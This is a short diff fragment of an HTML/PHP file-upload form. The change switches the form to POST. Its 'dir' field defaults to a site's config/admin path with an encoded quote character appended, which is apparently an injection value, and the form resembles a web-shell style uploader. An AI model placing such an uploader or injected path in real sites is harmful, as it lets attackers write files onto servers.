@@ -115,7 +115,7 @@ table { empty-cells:show; }
 </table>
 <hr>
 <left>
-<form method='GET' enctype='multipart/form-data'>
+<form method='POST' enctype='multipart/form-data'>
 <input type='file' name='gazaUP' size='23' >
 <input type='text' name='dir' value='/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/admin%27' >
 <input type='submit' value='Upload' size='35' >
